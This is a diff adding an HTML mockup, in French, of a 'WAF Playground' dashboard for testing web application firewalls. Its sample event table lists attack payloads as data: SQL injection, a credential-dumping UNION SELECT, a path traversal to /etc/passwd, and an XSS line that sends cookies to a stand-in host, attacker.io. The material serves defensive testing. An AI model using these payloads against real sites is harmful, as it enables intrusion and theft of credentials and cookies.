@@ -1,0 +1,596 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Dashboard — WAF Playground</title>
+  <style>
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+    :root {
+      --bg: #0f1117;
+      --surface: #1a1f2e;
+      --border: #2d3748;
+      --text-primary: #e2e8f0;
+      --text-secondary: #94a3b8;
+      --text-disabled: #4b5563;
+      --accent: #06b6d4;
+      --critical: #ef4444;
+      --high: #f97316;
+      --medium: #eab308;
+      --low: #3b82f6;
+      --ok: #22c55e;
+      --unknown: #6b7280;
+      --blocked: #a855f7;
+      --sidebar-w: 240px;
+    }
+
+    body {
+      font-family: system-ui, -apple-system, sans-serif;
+      background: var(--bg);
+      color: var(--text-primary);
+      min-height: 100vh;
+    }
+
+    /* ── Sidebar ── */
+    .sidebar {
+      position: fixed;
+      top: 0; left: 0;
+      width: var(--sidebar-w);
+      height: 100vh;
+      background: var(--surface);
+      border-right: 1px solid var(--border);
+      display: flex;
+      flex-direction: column;
+      overflow-y: auto;
+      z-index: 100;
+    }
+
+    .sidebar-logo {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      padding: 20px 16px 16px;
+      border-bottom: 1px solid var(--border);
+    }
+
+    .sidebar-logo svg { flex-shrink: 0; }
+
+    .sidebar-logo-text {
+      font-size: 15px;
+      font-weight: 700;
+      color: var(--text-primary);
+      letter-spacing: -0.01em;
+    }
+
+    .sidebar-logo-sub {
+      font-size: 10px;
+      color: var(--text-secondary);
+      text-transform: uppercase;
+      letter-spacing: 0.08em;
+    }
+
+    .sidebar-section-label {
+      padding: 16px 16px 6px;
+      font-size: 10px;
+      font-weight: 600;
+      color: var(--text-disabled);
+      text-transform: uppercase;
+      letter-spacing: 0.1em;
+    }
+
+    .sidebar-nav { padding: 0 8px; }
+
+    .nav-item {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      padding: 9px 10px;
+      border-radius: 6px;
+      font-size: 14px;
+      color: var(--text-secondary);
+      text-decoration: none;
+      margin-bottom: 2px;
+      transition: background 0.15s, color 0.15s;
+    }
+
+    .nav-item:hover { background: #232a3b; color: var(--text-primary); }
+    .nav-item.active { background: #232a3b; color: var(--accent); }
+    .nav-item.active svg { color: var(--accent); }
+
+    .sidebar-footer {
+      margin-top: auto;
+      padding: 12px 16px;
+      border-top: 1px solid var(--border);
+      font-size: 12px;
+      color: var(--text-disabled);
+    }
+
+    /* ── Main ── */
+    .main {
+      margin-left: var(--sidebar-w);
+      padding: 32px 32px 48px;
+      min-height: 100vh;
+    }
+
+    /* ── Page header ── */
+    .page-header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      margin-bottom: 28px;
+    }
+
+    .page-title {
+      font-size: 24px;
+      font-weight: 700;
+      color: var(--text-primary);
+    }
+
+    .isolation-badge {
+      display: flex;
+      align-items: center;
+      gap: 7px;
+      padding: 6px 14px;
+      background: rgba(34, 197, 94, 0.12);
+      border: 1px solid rgba(34, 197, 94, 0.3);
+      border-radius: 20px;
+      font-size: 13px;
+      font-weight: 600;
+      color: var(--ok);
+    }
+
+    /* ── MetricCards ── */
+    .metric-row {
+      display: grid;
+      grid-template-columns: repeat(4, 1fr);
+      gap: 16px;
+      margin-bottom: 32px;
+    }
+
+    .metric-card {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 20px;
+    }
+
+    .metric-label {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      font-size: 12px;
+      color: var(--text-secondary);
+      text-transform: uppercase;
+      letter-spacing: 0.06em;
+      font-weight: 600;
+      margin-bottom: 12px;
+    }
+
+    .metric-value {
+      font-size: 32px;
+      font-weight: 700;
+      color: var(--text-primary);
+      line-height: 1;
+      margin-bottom: 8px;
+    }
+
+    .metric-value span.unit {
+      font-size: 18px;
+      color: var(--text-secondary);
+      font-weight: 500;
+    }
+
+    .metric-denom {
+      font-size: 12px;
+      color: var(--text-secondary);
+      margin-bottom: 6px;
+    }
+
+    .metric-trend {
+      display: flex;
+      align-items: center;
+      gap: 5px;
+      font-size: 12px;
+    }
+
+    .trend-up { color: var(--ok); }
+    .trend-stable { color: var(--text-secondary); }
+    .trend-null { color: var(--text-disabled); font-style: italic; }
+
+    /* ── Section headers ── */
+    .section-header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      margin-bottom: 14px;
+    }
+
+    .section-title {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      font-size: 16px;
+      font-weight: 600;
+      color: var(--text-primary);
+    }
+
+    .see-all {
+      font-size: 13px;
+      color: var(--accent);
+      text-decoration: none;
+    }
+
+    .see-all:hover { text-decoration: underline; }
+
+    /* ── Table ── */
+    .table-wrap {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      overflow: hidden;
+      margin-bottom: 32px;
+    }
+
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      font-size: 13px;
+    }
+
+    thead th {
+      padding: 12px 16px;
+      text-align: left;
+      font-size: 11px;
+      font-weight: 600;
+      color: var(--text-secondary);
+      text-transform: uppercase;
+      letter-spacing: 0.06em;
+      border-bottom: 1px solid var(--border);
+      background: rgba(255,255,255,0.02);
+    }
+
+    tbody tr:not(:last-child) td { border-bottom: 1px solid var(--border); }
+    tbody tr:hover td { background: rgba(255,255,255,0.025); }
+
+    tbody td {
+      padding: 11px 16px;
+      color: var(--text-primary);
+      vertical-align: middle;
+    }
+
+    .ts { font-family: ui-monospace, monospace; font-size: 12px; color: var(--text-secondary); }
+    .payload { font-family: ui-monospace, monospace; font-size: 12px; max-width: 220px; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; color: var(--text-secondary); }
+    .engine-tag { font-size: 12px; color: var(--text-primary); }
+
+    /* ── SeverityBadge ── */
+    .badge {
+      display: inline-flex;
+      align-items: center;
+      gap: 5px;
+      padding: 3px 9px;
+      border-radius: 12px;
+      font-size: 11px;
+      font-weight: 700;
+      text-transform: uppercase;
+      letter-spacing: 0.04em;
+    }
+
+    .badge-critical { background: rgba(239,68,68,0.15); color: var(--critical); border: 1px solid rgba(239,68,68,0.25); }
+    .badge-high     { background: rgba(249,115,22,0.15); color: var(--high);     border: 1px solid rgba(249,115,22,0.25); }
+    .badge-medium   { background: rgba(234,179,8,0.15);  color: var(--medium);   border: 1px solid rgba(234,179,8,0.25); }
+    .badge-low      { background: rgba(59,130,246,0.15); color: var(--low);      border: 1px solid rgba(59,130,246,0.25); }
+    .badge-ok       { background: rgba(34,197,94,0.15);  color: var(--ok);       border: 1px solid rgba(34,197,94,0.25); }
+    .badge-blocked  { background: rgba(168,85,247,0.15); color: var(--blocked);  border: 1px solid rgba(168,85,247,0.25); }
+    .badge-unknown  { background: rgba(107,114,128,0.15);color: var(--unknown);  border: 1px solid rgba(107,114,128,0.25); }
+
+    /* ── Status dot ── */
+    .status-dot {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      font-size: 12px;
+    }
+
+    .dot { width: 7px; height: 7px; border-radius: 50%; flex-shrink: 0; }
+    .dot-blocked { background: var(--blocked); }
+    .dot-pass    { background: var(--ok); }
+    .dot-detect  { background: var(--medium); }
+
+    /* ── Campaigns section ── */
+    .campaign-list {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      overflow: hidden;
+    }
+
+    .campaign-row {
+      padding: 16px 20px;
+      display: grid;
+      grid-template-columns: 1fr 220px 120px;
+      align-items: center;
+      gap: 16px;
+    }
+
+    .campaign-row:not(:last-child) { border-bottom: 1px solid var(--border); }
+    .campaign-row:hover { background: rgba(255,255,255,0.025); }
+
+    .campaign-name {
+      font-size: 14px;
+      font-weight: 600;
+      color: var(--text-primary);
+      margin-bottom: 3px;
+    }
+
+    .campaign-meta { font-size: 12px; color: var(--text-secondary); }
+
+    .progress-bar-wrap {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+
+    .progress-bar {
+      flex: 1;
+      height: 6px;
+      background: rgba(255,255,255,0.08);
+      border-radius: 4px;
+      overflow: hidden;
+    }
+
+    .progress-fill {
+      height: 100%;
+      border-radius: 4px;
+      background: var(--accent);
+    }
+
+    .progress-pct {
+      font-size: 12px;
+      color: var(--text-secondary);
+      white-space: nowrap;
+      min-width: 32px;
+      text-align: right;
+    }
+  </style>
+</head>
+<body>
+
+<!-- ══ SIDEBAR ══ -->
+<aside class="sidebar">
+  <div class="sidebar-logo">
+    <svg width="28" height="28" viewBox="0 0 28 28" fill="none" xmlns="http://www.w3.org/2000/svg">
+      <rect width="28" height="28" rx="7" fill="#06b6d4" fill-opacity="0.15"/>
+      <path d="M14 4L6 8v7c0 4.5 3.3 8.7 8 10 4.7-1.3 8-5.5 8-10V8L14 4z" stroke="#06b6d4" stroke-width="1.5" fill="none" stroke-linejoin="round"/>
+      <path d="M10 14l3 3 5-5" stroke="#06b6d4" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/>
+    </svg>
+    <div>
+      <div class="sidebar-logo-text">WAF Playground</div>
+      <div class="sidebar-logo-sub">v0.1 · Prototype</div>
+    </div>
+  </div>
+
+  <div class="sidebar-section-label">Navigation</div>
+  <nav class="sidebar-nav">
+    <a href="dashboard.html" class="nav-item active">
+      <svg width="16" height="16" viewBox="0 0 16 16" fill="none"><rect x="1" y="1" width="6" height="6" rx="1.5" stroke="currentColor" stroke-width="1.5"/><rect x="9" y="1" width="6" height="6" rx="1.5" stroke="currentColor" stroke-width="1.5"/><rect x="1" y="9" width="6" height="6" rx="1.5" stroke="currentColor" stroke-width="1.5"/><rect x="9" y="9" width="6" height="6" rx="1.5" stroke="currentColor" stroke-width="1.5"/></svg>
+      Dashboard
+    </a>
+    <a href="#" class="nav-item">
+      <svg width="16" height="16" viewBox="0 0 16 16" fill="none"><path d="M2 4h12M2 8h12M2 12h7" stroke="currentColor" stroke-width="1.5" stroke-linecap="round"/></svg>
+      Événements
+    </a>
+    <a href="investigation.html" class="nav-item">
+      <svg width="16" height="16" viewBox="0 0 16 16" fill="none"><circle cx="7" cy="7" r="4.5" stroke="currentColor" stroke-width="1.5"/><path d="M10.5 10.5L14 14" stroke="currentColor" stroke-width="1.5" stroke-linecap="round"/></svg>
+      Investigation
+    </a>
+    <a href="#" class="nav-item">
+      <svg width="16" height="16" viewBox="0 0 16 16" fill="none"><path d="M3 12V7M7 12V4M11 12V9" stroke="currentColor" stroke-width="1.5" stroke-linecap="round"/></svg>
+      Campagnes
+    </a>
+    <a href="benchmark.html" class="nav-item">
+      <svg width="16" height="16" viewBox="0 0 16 16" fill="none"><path d="M2 13l4-4 3 3 5-6" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/></svg>
+      Benchmark
+    </a>
+  </nav>
+
+  <div class="sidebar-section-label" style="margin-top:16px">Configuration</div>
+  <nav class="sidebar-nav">
+    <a href="#" class="nav-item">
+      <svg width="16" height="16" viewBox="0 0 16 16" fill="none"><circle cx="8" cy="8" r="2.5" stroke="currentColor" stroke-width="1.5"/><path d="M8 1v2M8 13v2M1 8h2M13 8h2M2.93 2.93l1.42 1.42M11.65 11.65l1.42 1.42M2.93 13.07l1.42-1.42M11.65 4.35l1.42-1.42" stroke="currentColor" stroke-width="1.3" stroke-linecap="round"/></svg>
+      Moteurs WAF
+    </a>
+    <a href="#" class="nav-item">
+      <svg width="16" height="16" viewBox="0 0 16 16" fill="none"><path d="M14 10c0 2.2-1.8 4-4 4H4a3 3 0 010-6h.1A5 5 0 0114 10z" stroke="currentColor" stroke-width="1.5" stroke-linejoin="round"/></svg>
+      Isolation
+    </a>
+  </nav>
+
+  <div class="sidebar-footer">
+    <!-- FICTIF -->
+    Env : local · <span style="color:var(--ok)">●</span> Actif
+  </div>
+</aside>
+
+<!-- ══ MAIN ══ -->
+<main class="main">
+
+  <!-- Page header -->
+  <div class="page-header">
+    <h1 class="page-title">Dashboard</h1>
+    <!-- FICTIF -->
+    <div class="isolation-badge">
+      <svg width="15" height="15" viewBox="0 0 15 15" fill="none">
+        <path d="M7.5 1.5L2 4v5c0 3.3 2.4 6.4 5.5 7.4C10.6 15.4 13 12.3 13 9V4L7.5 1.5z" stroke="currentColor" stroke-width="1.4" fill="none" stroke-linejoin="round"/>
+        <path d="M5 7.5l2 2 3-3" stroke="currentColor" stroke-width="1.4" stroke-linecap="round" stroke-linejoin="round"/>
+      </svg>
+      Isolation PASS
+    </div>
+  </div>
+
+  <!-- MetricCards -->
+  <!-- FICTIF -->
+  <div class="metric-row">
+
+    <div class="metric-card">
+      <div class="metric-label">
+        <svg width="14" height="14" viewBox="0 0 14 14" fill="none"><path d="M7 1L2 3.5v4c0 3 2.1 5.7 5 6.5 2.9-.8 5-3.5 5-6.5v-4L7 1z" stroke="currentColor" stroke-width="1.3" fill="none"/></svg>
+        Campagnes actives
+      </div>
+      <div class="metric-value">3</div>
+      <div class="metric-trend trend-stable">
+        <svg width="13" height="13" viewBox="0 0 13 13" fill="none"><path d="M2 6.5h9" stroke="currentColor" stroke-width="1.5" stroke-linecap="round"/></svg>
+        Stable
+      </div>
+    </div>
+
+    <div class="metric-card">
+      <div class="metric-label">
+        <svg width="14" height="14" viewBox="0 0 14 14" fill="none"><circle cx="7" cy="7" r="5.5" stroke="currentColor" stroke-width="1.3"/><path d="M7 4v3l2 2" stroke="currentColor" stroke-width="1.3" stroke-linecap="round"/></svg>
+        Événements (24h)
+      </div>
+      <div class="metric-value">1 247</div>
+      <div class="metric-trend trend-up">
+        <svg width="13" height="13" viewBox="0 0 13 13" fill="none"><path d="M2 9l4-4 3 3 4-5" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/></svg>
+        +12 % vs hier
+      </div>
+    </div>
+
+    <div class="metric-card">
+      <div class="metric-label">
+        <svg width="14" height="14" viewBox="0 0 14 14" fill="none"><rect x="1.5" y="1.5" width="11" height="11" rx="2" stroke="currentColor" stroke-width="1.3"/><path d="M4.5 7h5M4.5 9.5h3" stroke="currentColor" stroke-width="1.3" stroke-linecap="round"/></svg>
+        Taux blocage moyen
+      </div>
+      <div class="metric-value">68<span class="unit"> %</span></div>
+      <div class="metric-trend trend-up">
+        <svg width="13" height="13" viewBox="0 0 13 13" fill="none"><path d="M2 9l4-4 3 3 4-5" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/></svg>
+        +3 pts
+      </div>
+    </div>
+
+    <div class="metric-card">
+      <div class="metric-label">
+        <svg width="14" height="14" viewBox="0 0 14 14" fill="none"><circle cx="7" cy="7" r="5.5" stroke="currentColor" stroke-width="1.3"/><path d="M5 7l2 2 3-3" stroke="currentColor" stroke-width="1.3" stroke-linecap="round" stroke-linejoin="round"/></svg>
+        Moteurs configurés
+      </div>
+      <div class="metric-value">2</div>
+      <div class="metric-denom">sur 3 détectés</div>
+      <div class="metric-trend trend-null">Tendance non disponible</div>
+    </div>
+
+  </div>
+  <!-- /MetricCards -->
+
+  <!-- Derniers événements -->
+  <div class="section-header">
+    <div class="section-title">
+      <svg width="16" height="16" viewBox="0 0 16 16" fill="none"><path d="M2 4h12M2 8h12M2 12h7" stroke="#06b6d4" stroke-width="1.5" stroke-linecap="round"/></svg>
+      Derniers événements
+    </div>
+    <a href="#" class="see-all">Voir tout →</a>
+  </div>
+
+  <!-- FICTIF -->
+  <div class="table-wrap" style="margin-bottom:32px">
+    <table>
+      <thead>
+        <tr>
+          <th>Horodatage</th>
+          <th>Sévérité</th>
+          <th>Moteur</th>
+          <th>Payload</th>
+          <th>Statut</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr>
+          <td class="ts">2026-12-11 14:38:02</td>
+          <td><span class="badge badge-critical"><svg width="10" height="10" viewBox="0 0 10 10" fill="none"><path d="M5 2v3M5 7v.5" stroke="currentColor" stroke-width="1.4" stroke-linecap="round"/><circle cx="5" cy="5" r="4" stroke="currentColor" stroke-width="1.2"/></svg>Critical</span></td>
+          <td class="engine-tag">ModSecurity</td>
+          <td class="payload" title="' OR 1=1 -- DROP TABLE users">&#x27; OR 1=1 -- DROP TABLE users</td>
+          <td><span class="status-dot"><span class="dot dot-blocked"></span>Bloqué</span></td>
+        </tr>
+        <tr>
+          <td class="ts">2026-12-11 14:35:47</td>
+          <td><span class="badge badge-high"><svg width="10" height="10" viewBox="0 0 10 10" fill="none"><path d="M5 2v3M5 7v.5" stroke="currentColor" stroke-width="1.4" stroke-linecap="round"/><circle cx="5" cy="5" r="4" stroke="currentColor" stroke-width="1.2"/></svg>High</span></td>
+          <td class="engine-tag">Coraza</td>
+          <td class="payload" title="&lt;script&gt;document.location='https://attacker.io/c?c='+document.cookie&lt;/script&gt;">&lt;script&gt;document.location='https://attacker.io/c?c='+...</td>
+          <td><span class="status-dot"><span class="dot dot-blocked"></span>Bloqué</span></td>
+        </tr>
+        <tr>
+          <td class="ts">2026-12-11 14:33:11</td>
+          <td><span class="badge badge-medium"><svg width="10" height="10" viewBox="0 0 10 10" fill="none"><path d="M5 2v3M5 7v.5" stroke="currentColor" stroke-width="1.4" stroke-linecap="round"/><circle cx="5" cy="5" r="4" stroke="currentColor" stroke-width="1.2"/></svg>Medium</span></td>
+          <td class="engine-tag">ModSecurity</td>
+          <td class="payload" title="../../../etc/passwd">../../../etc/passwd</td>
+          <td><span class="status-dot"><span class="dot dot-detect"></span>Détecté</span></td>
+        </tr>
+        <tr>
+          <td class="ts">2026-12-11 14:29:58</td>
+          <td><span class="badge badge-high"><svg width="10" height="10" viewBox="0 0 10 10" fill="none"><path d="M5 2v3M5 7v.5" stroke="currentColor" stroke-width="1.4" stroke-linecap="round"/><circle cx="5" cy="5" r="4" stroke="currentColor" stroke-width="1.2"/></svg>High</span></td>
+          <td class="engine-tag">Coraza</td>
+          <td class="payload" title="UNION SELECT username,password FROM users--">UNION SELECT username,password FROM users--</td>
+          <td><span class="status-dot"><span class="dot dot-blocked"></span>Bloqué</span></td>
+        </tr>
+        <tr>
+          <td class="ts">2026-12-11 14:21:33</td>
+          <td><span class="badge badge-low"><svg width="10" height="10" viewBox="0 0 10 10" fill="none"><path d="M5 2v3M5 7v.5" stroke="currentColor" stroke-width="1.4" stroke-linecap="round"/><circle cx="5" cy="5" r="4" stroke="currentColor" stroke-width="1.2"/></svg>Low</span></td>
+          <td class="engine-tag">ModSecurity</td>
+          <td class="payload" title="?id=1&amp;debug=true">?id=1&amp;debug=true</td>
+          <td><span class="status-dot"><span class="dot dot-pass"></span>Passé</span></td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <!-- Campagnes en cours -->
+  <div class="section-header">
+    <div class="section-title">
+      <svg width="16" height="16" viewBox="0 0 16 16" fill="none"><path d="M3 13V7M7 13V4M11 13V9" stroke="#06b6d4" stroke-width="1.5" stroke-linecap="round"/></svg>
+      Campagnes en cours
+    </div>
+    <a href="#" class="see-all">Gérer →</a>
+  </div>
+
+  <!-- FICTIF -->
+  <div class="campaign-list">
+    <div class="campaign-row">
+      <div>
+        <div class="campaign-name">SQLi-ModSec</div>
+        <div class="campaign-meta">OWASP CRS 3.3 · 847 requêtes envoyées / 1 000</div>
+      </div>
+      <div class="progress-bar-wrap">
+        <div class="progress-bar">
+          <div class="progress-fill" style="width:85%"></div>
+        </div>
+        <span class="progress-pct">85 %</span>
+      </div>
+      <div>
+        <span class="badge badge-ok">
+          <svg width="10" height="10" viewBox="0 0 10 10" fill="none"><path d="M2 5l2.5 2.5L8 2.5" stroke="currentColor" stroke-width="1.4" stroke-linecap="round" stroke-linejoin="round"/></svg>
+          En cours
+        </span>
+      </div>
+    </div>
+    <div class="campaign-row">
+      <div>
+        <div class="campaign-name">XSS-Coraza</div>
+        <div class="campaign-meta">OWASP CRS 3.3 · 400 requêtes envoyées / 1 000</div>
+      </div>
+      <div class="progress-bar-wrap">
+        <div class="progress-bar">
+          <div class="progress-fill" style="width:40%; background:#eab308"></div>
+        </div>
+        <span class="progress-pct">40 %</span>
+      </div>
+      <div>
+        <span class="badge badge-medium">
+          <svg width="10" height="10" viewBox="0 0 10 10" fill="none"><circle cx="5" cy="5" r="3.5" stroke="currentColor" stroke-width="1.3"/><path d="M5 3v2.3l1.5 1" stroke="currentColor" stroke-width="1.2" stroke-linecap="round"/></svg>
+          En attente
+        </span>
+      </div>
+    </div>
+  </div>
+
+</main>
+</body>
+</html>
